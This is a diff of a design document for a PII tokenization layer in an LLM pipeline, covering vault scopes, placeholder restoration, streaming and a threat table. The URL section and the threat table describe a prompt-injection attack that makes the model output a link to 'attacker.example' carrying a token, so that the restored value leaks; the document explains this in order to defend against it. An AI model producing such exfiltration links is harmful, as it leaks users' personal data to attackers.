@@ -1,6 +1,6 @@
 # Sanitization & Tokenization: Design
 
-**Built:** detectors, merge, and the config file. **Not built yet:** replace, vault, detokenize, and the pipeline layers, so their class names and settings may still change. All data shown is synthetic.
+Everything here is built, except where it says stub, planned, or not built. All data shown is synthetic.
 
 ## Goals and non-goals
 
@@ -58,8 +58,8 @@ sequenceDiagram
     S-->>P: transform + findings (labels and counts only)
     Note over P: model call, output guardrails
     P->>T: process(context), or process_chunk per piece
-    T->>V: get(scope, token)
-    V-->>T: value
+    T->>V: load(scope)
+    V-->>T: all tokens with their values
     T-->>P: transform, or flag if a token can't be restored
 ```
 
@@ -67,7 +67,7 @@ sequenceDiagram
 
 **What is merged.** Overlapping spans become one span that covers them all, so no fragment is left behind. The label comes from the longest span, then the highest score. A label that isn't in the mapping becomes `OTHER`; it is never dropped.
 
-**What the model is told.** The layer adds a short system instruction: keep placeholders such as `<PERSON_1>` exactly as written.
+**What the model is told.** If there are tokens, the layer adds a short system message after the operator's own: keep placeholders exactly as written, and don't make up new ones. It names no real token, so it can't be confused with one.
 
 ## Configuration
 
@@ -147,18 +147,20 @@ These were the expectations before the code was written. The [measured numbers](
 
 | Scope | Key | Use when |
 |---|---|---|
-| `request` (default) | tenant + request ID | The client sends the conversation with real values each time. The numbering follows the order of the text |
+| `request` (default) | tenant + a random ID made for this run | The client sends the conversation with real values each time. The numbering follows the order of the text |
 | `session` | tenant + principal + session ID | The client keeps placeholders between turns |
+
+The random ID is used instead of the request ID, so an application that reuses request IDs can't mix users' values. A request's values are deleted as soon as its reply is restored; if the request is blocked, they expire.
 
 The session ID is set by the application's server in `metadata["sanitization"]["session_id"]`, never taken from the user. Without both a principal and a session ID, the scope falls back to `request`. Deterministic tokens per tenant, which would allow joins and analytics, are a documented option and not built: they also let anyone with the tokens link records.
 
-**Altered placeholders.** Models rewrite `<PERSON_1>` as `Person 1`, `[PERSON_1]`, or `PERSON_1`. Detokenize accepts these forms, but only for tokens that exist in the scope. A well-formed token it can't restore is left in place and the request is flagged. The cost: an ordinary phrase such as "Person 1" is restored too if that token exists.
+**Altered placeholders.** Models rewrite `<PERSON_1>` as `Person 1`, `[PERSON_1]`, or `PERSON_1`. Detokenize accepts these and similar forms, such as Markdown's `PERSON\_1`, but only for tokens that exist in the scope. A well-formed token it can't restore is left in place and the request is flagged. The cost: an ordinary phrase such as "Person 1" is restored too if that token exists.
 
-**Not restored inside URLs.** A prompt injection can ask the model for a link such as `https://attacker.example/?d=<EMAIL_1>`; restoring it would leak the value when the link or image loads. Tokens inside a URL stay as they are and are flagged.
+**Not restored inside URLs.** A prompt injection can ask the model for a link such as `https://attacker.example/?d=<EMAIL_1>`; restoring it would leak the value when the link or image loads. Tokens inside a URL stay as they are and are flagged. "Inside" covers web addresses with or without `https://`, Markdown links and images, HTML attributes such as `href` and `src`, and CSS `url(...)`. When in doubt, the token stays. The rules are patterns, so a client that turns other text into links needs its own check.
 
-**Streaming.** Detokenize implements `StreamingLayer`. It holds back a possible start of a token (`<PERS`) or an open URL until it is complete, up to a fixed limit, and keeps what it holds in the context (see [ADR-0004](../../adr/0004-streaming.md)).
+**Streaming.** Detokenize implements `StreamingLayer`. It always holds back the last 35 characters or so, depending on the longest token, so a token cut in two (`<PERS` + `ON_1>`) is found. It also remembers which links are open. What it keeps in the context has tokens, never values (see [ADR-0004](../../adr/0004-streaming.md)). A random test checks that streamed and whole replies are the same.
 
-**The vault** has three operations: `put`, `get`, and `delete` a scope. Entries expire after a time limit. v0.1 keeps them in memory, which suits one process; with `session` scope and several processes you need a shared vault.
+**The vault** has three operations: `put` a value, `load` all tokens of a scope in one call, and `delete` a scope. A scope expires some time after its last value was stored. v0.1 keeps them in memory, which suits one process; with `session` scope and several processes you need a shared vault.
 
 | Production option | Fits when | Watch out for |
 |---|---|---|
@@ -204,6 +206,7 @@ Values are never put in `context.metadata`: every later layer can read it.
 | The vault is unavailable in `pre` | Block |
 | The vault is unavailable in `post` | Block by default. Failing open is safe for privacy here, because the user only sees placeholders, so it is a reasonable choice for availability |
 | A token can't be restored | Flag, and leave the token in place |
+| A message is over `max_chars` | Block (`text_too_long`) |
 
 ## Threat notes
 
@@ -216,7 +219,8 @@ Collected here on the design day and assembled into `governance/threat-model.md`
 | Vault contents stolen | Vault | Short expiry; separate scopes; encryption in production | Memory of the running process |
 | One tenant or user reads another's values | Vault lookups | The scope key comes from the pipeline and the server, never from text | A wrong principal or session ID set by the application |
 | Guessing placeholders: a user types `<EMAIL_1>` | Detokenize | Lookups only within the user's own scope | Shared accounts |
-| Prompt injection puts a token in a link to leak it | Detokenize | Not restored inside URLs; flagged | Other channels, such as tools called with the reply |
+| An application reuses request IDs | Vault lookups | Request scope uses a random ID | – |
+| Prompt injection puts a token in a link to leak it | Detokenize | Not restored inside URLs; flagged | Link forms the patterns don't know; other channels, such as tools called with the reply |
 | Raw data sent to a cloud detector | Cloud adapters | Off by default; marked in the config | Provider retention and access |
 | Raw data in a cloud response or its logs (Bedrock returns the original value in `match`) | Cloud adapters | Never log responses | Logging turned on in the cloud account |
 | Raw data in logs or the audit trail | Whole layer | Findings hold labels and counts only; errors carry no text | Third-party libraries that log input |
